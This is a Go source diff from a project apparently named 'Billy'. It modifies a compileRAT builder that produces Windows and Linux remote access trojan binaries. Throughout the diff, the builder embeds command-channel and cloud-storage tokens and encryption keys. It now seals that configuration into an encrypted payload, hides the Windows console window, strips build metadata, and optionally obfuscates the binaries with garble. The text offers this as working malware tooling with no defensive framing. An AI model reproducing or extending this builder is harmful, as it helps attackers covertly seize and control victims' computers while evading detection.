@@ -5,12 +5,16 @@ import (
 	"Billy/domain/controlChannel"
 	"Billy/domain/encryption"
 	"Billy/domain/errs"
+	"Billy/domain/injection"
 	"Billy/domain/settings"
 	"Billy/domain/storage"
 	"Billy/internal/branch"
 	"Billy/internal/cli"
+	"bytes"
+	"compress/gzip"
 	"context"
 	"crypto/rand"
+	"encoding/base64"
 	"encoding/json"
 	"fmt"
 	"io"
@@ -142,6 +146,35 @@ func encryptConfig(config settings.SettingsRoot, key string, salt string) (strin
 	return encrypted, nil
 }
 
+func packLocales() (string, string, error) {
+	pack := func(lang string) (string, error) {
+		path := filepath.Join(constants.AgentI18nLocalesDir, fmt.Sprintf("active.%s.toml", lang))
+		data, err := os.ReadFile(path)
+		if err != nil {
+			return "", err
+		}
+		var buf bytes.Buffer
+		zw := gzip.NewWriter(&buf)
+		if _, err := zw.Write(data); err != nil {
+			return "", err
+		}
+		if err := zw.Close(); err != nil {
+			return "", err
+		}
+		return base64.StdEncoding.EncodeToString(buf.Bytes()), nil
+	}
+
+	en, err := pack("en")
+	if err != nil {
+		return "", "", err
+	}
+	ru, err := pack("ru")
+	if err != nil {
+		return "", "", err
+	}
+	return en, ru, nil
+}
+
 func generateRandomPath(length int) string {
 	const chars = "abcdefghijklmnopqrstuvwxyz0123456789"
 	b := make([]byte, length)
@@ -153,7 +186,6 @@ func generateRandomPath(length int) string {
 }
 
 func compileRAT(tmpDir string, controlChannelName, controlChannelToken, branchPath string, encryptionKeys encryption.EncryptionKeys, cloudStorageName string, cloudStorageToken string, obfuscation, debugBuild bool) error {
-	pkgPath := constants.AgentInjectedPath
 	outputPathLinux := filepath.Join(tmpDir, constants.BinDir, constants.AgentFileNameLinux)
 	outputPathWindows := filepath.Join(tmpDir, constants.BinDir, constants.AgentFileNameWindows)
 
@@ -162,35 +194,52 @@ func compileRAT(tmpDir string, controlChannelName, controlChannelToken, branchPa
 		return err
 	}
 
-	ldflags_windows := fmt.Sprintf("-s -w -H=windowsgui -X '%[1]s.RawControlChannelName=%[2]s' "+
-		"-X '%[1]s.RawControlChannelToken=%[3]s' "+
-		"-X '%[1]s.RawBranchPath=%[4]s' "+
-		"-X '%[1]s.RawEncryptionKeys=%[5]s' "+
-		"-X '%[1]s.RawCloudStorageName=%[6]s' "+
-		"-X '%[1]s.RawCloudStorageToken=%[7]s' ",
-		pkgPath, controlChannelName, controlChannelToken, branchPath, string(encryptionKeysJson), cloudStorageName, cloudStorageToken)
-
-	ldflags_linux := fmt.Sprintf("-s -w -X '%[1]s.RawControlChannelName=%[2]s' "+
-		"-X '%[1]s.RawControlChannelToken=%[3]s' "+
-		"-X '%[1]s.RawBranchPath=%[4]s' "+
-		"-X '%[1]s.RawEncryptionKeys=%[5]s' "+
-		"-X '%[1]s.RawCloudStorageName=%[6]s' "+
-		"-X '%[1]s.RawCloudStorageToken=%[7]s' ",
-		pkgPath, controlChannelName, controlChannelToken, branchPath, string(encryptionKeysJson), cloudStorageName, cloudStorageToken)
-
-	var tags []string
-	if debugBuild {
-		tags = []string{"-tags", "debug"}
+	payload := &injection.Payload{
+		ControlChannelName:  controlChannelName,
+		ControlChannelToken: controlChannelToken,
+		BranchPath:          branchPath,
+		CloudStorageName:    cloudStorageName,
+		CloudStorageToken:   cloudStorageToken,
+		EncryptionKeysJSON:  string(encryptionKeysJson),
 	}
 
-	windowsArgs := append(append([]string{"build"}, tags...), "-ldflags", ldflags_windows, "-o", outputPathWindows, constants.AgentMainFile)
-	linuxArgs := append(append([]string{"build"}, tags...), "-ldflags", ldflags_linux, "-o", outputPathLinux, constants.AgentMainFile)
+	encB64, keyB64, err := injection.Seal(payload)
+	if err != nil {
+		return fmt.Errorf("failed to seal injected payload: %w", err)
+	}
+
+	localeEn, localeRu, err := packLocales()
+	if err != nil {
+		return fmt.Errorf("failed to pack locales: %w", err)
+	}
+
+	ldflagsPkg := "Billy/agent/internal/injected"
+	ldflags_windows := fmt.Sprintf("-s -w -H=windowsgui -X '%[1]s.RawEnc=%[2]s' -X '%[1]s.RawEncKey=%[3]s' -X '%[1]s.LocaleEnGzB64=%[4]s' -X '%[1]s.LocaleRuGzB64=%[5]s'",
+		ldflagsPkg, encB64, keyB64, localeEn, localeRu)
+
+	ldflags_linux := fmt.Sprintf("-s -w -X '%[1]s.RawEnc=%[2]s' -X '%[1]s.RawEncKey=%[3]s' -X '%[1]s.LocaleEnGzB64=%[4]s' -X '%[1]s.LocaleRuGzB64=%[5]s'",
+		ldflagsPkg, encB64, keyB64, localeEn, localeRu)
+
+	baseArgs := []string{
+		"build",
+		"-trimpath",
+		"-buildvcs=false",
+	}
+
+	if debugBuild {
+		baseArgs = append(baseArgs, "-tags", "debug")
+	}
+
+	targetPkg := constants.AgentPackagePath
+
+	windowsArgs := append(append([]string{}, baseArgs...), "-ldflags", ldflags_windows, "-o", outputPathWindows, targetPkg)
+	linuxArgs := append(append([]string{}, baseArgs...), "-ldflags", ldflags_linux, "-o", outputPathLinux, targetPkg)
 
 	var cmdWindows, cmdLinux *exec.Cmd
 
 	if obfuscation {
-		cmdWindows = exec.Command("garble", append([]string{"-tiny", "-literals"}, windowsArgs...)...)
-		cmdLinux = exec.Command("garble", append([]string{"-tiny", "-literals"}, linuxArgs...)...)
+		cmdWindows = exec.Command("garble", append([]string{"-tiny"}, windowsArgs...)...)
+		cmdLinux = exec.Command("garble", append([]string{"-tiny"}, linuxArgs...)...)
 	} else {
 		cmdWindows = exec.Command("go", windowsArgs...)
 		cmdLinux = exec.Command("go", linuxArgs...)
